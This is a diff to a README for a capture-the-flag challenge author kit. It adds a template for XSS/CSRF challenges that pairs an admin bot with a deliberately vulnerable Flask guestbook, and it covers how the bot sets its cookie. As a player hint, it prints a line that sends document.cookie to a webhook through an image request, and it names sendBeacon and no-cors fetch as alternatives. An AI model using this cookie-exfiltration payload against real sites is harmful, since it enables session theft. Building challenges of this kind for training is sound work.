@@ -1,16 +1,17 @@
 # rCTF challenge author kit
 
-This folder contains two Konata templates and local scripts for creating
-challenges. It does not contain CI/CD configuration.
+This folder contains three Konata templates (`static`, `dynamic`, `client-side`)
+and local scripts for creating challenges. It does not contain CI/CD configuration.
 
 ```text
 challenges/
 ├── templates/
 │   ├── static/
-│   └── dynamic/
+│   ├── dynamic/
+│   └── client-side/
 └── scripts/
     ├── new-challenge.sh
-  ├── validate.py
+    ├── validate.py
     └── gen-port.py
 ```
 
@@ -33,10 +34,14 @@ Run the generator from the repository root:
 ```bash
 ./scripts/new-challenge.sh static rev hello-rev
 ./scripts/new-challenge.sh dynamic web dummy-web
+./scripts/new-challenge.sh client-side web guestbook-xss
 ```
 
 The destination is `<category>/<slug>`. Use lowercase letters, digits, and
-dashes for both values. Keep the slug unchanged after release because Konata
+dashes for both values. `<kind>` is `static`, `dynamic`, or `client-side`.
+The generator renames `*.template.yaml` and `*.template.ts` files (dropping
+`.template`) and fills in `__CATEGORY__` and `__SLUG__` in `.yaml`, `.md`, `.py`,
+and `.ts` files. Keep the slug unchanged after release because Konata
 uses the path to identify the challenge.
 
 ## Static template
@@ -97,6 +102,93 @@ expose:
     shouldDisplay: true
     title: TCP challenge
 ```
+
+## Client-Side / Admin Bot Template
+
+Use `client-side` for XSS/CSRF challenges where the rCTF Admin Bot visits a
+player-submitted URL. It is the `dynamic` template plus:
+
+- `adminBot: file: ./admin-bot.ts` in `kona.yaml`;
+- `admin-bot.ts`, the bot script (generated from `admin-bot.template.ts`);
+- `challenge/`, a deliberately vulnerable Flask app (stored XSS on the
+  guestbook, flag behind `/admin/dashboard`).
+
+```bash
+./scripts/new-challenge.sh client-side web guestbook-xss
+```
+
+### Dynamic domains
+
+rCTF instancer domains are randomized per team, so the bot must never hardcode
+a host. Extract it from the URL the player submitted:
+
+```ts
+const domain = new URL(url).hostname;
+```
+
+Use that value as the cookie `domain`. The bot rejects non-HTTPS URLs because
+the cookie is `secure` and would never be sent over plain HTTP.
+
+### Opaque tokens
+
+Never put the raw flag in the cookie. If you do, any player who steals the
+cookie has the flag without ever reaching the intended protected functionality.
+Set the cookie to `sha256(FLAG)` instead, and have the backend compare against
+the same hash:
+
+```ts
+// admin-bot.ts
+const token = await sha256Hex(flag);
+```
+
+```python
+# server.py
+ADMIN_TOKEN = hashlib.sha256(FLAG.encode()).hexdigest()
+```
+
+The stolen token is only useful when replayed against the challenge instance,
+where the backend reveals the flag.
+
+### Sandbox restrictions
+
+> **Warning:** `node:*` modules are blocked in the admin bot sandbox.
+> `import { createHash } from 'node:crypto'` will fail.
+
+Use the Web Crypto API instead. The template ships a `sha256Hex` helper built on
+`crypto.subtle.digest`. Bun's own `sleep` (`import { sleep } from 'bun'`) is
+fine.
+
+### CORS warning (player hint)
+
+Players usually exfiltrate to a webhook such as
+[webhook.site](https://webhook.site/). A plain cross-origin `fetch()` will often
+fail there because of CORS, and players lose time debugging a working payload.
+Add a hint to the challenge description telling players to exfiltrate with one
+of:
+
+- an `<img>` tag (`new Image().src = 'https://webhook/?c=' + document.cookie`);
+- `navigator.sendBeacon(...)`;
+- `fetch(..., {mode: 'no-cors'})`.
+
+The template description already includes a short version of this hint; keep or
+reword it.
+
+### Validation checklist
+
+Before syncing a `client-side` challenge, confirm:
+
+- [ ] `httpOnly: false` is set on the bot's cookie if the intended solution is
+      cookie theft (with `httpOnly: true`, `document.cookie` cannot read it).
+- [ ] `secure: true` is set, and the endpoint `kind` is still `https`.
+- [ ] The bot's hash logic matches the backend's: hex SHA-256 of the UTF-8 flag
+      on both sides.
+- [ ] The cookie `domain` comes from `new URL(url).hostname`, not a constant.
+- [ ] `admin-bot.ts` uses no `node:*` imports.
+- [ ] The cookie name (`session`) matches the one the backend reads.
+- [ ] The description tells players how to exfiltrate (`<img>`, `sendBeacon`, or
+      `no-cors` fetch) without revealing the solution.
+- [ ] All `__REPLACE_ME__` values are replaced, and the image runs locally with
+      `RCTF_FLAG` set.
 
 ## Validate and sync
 
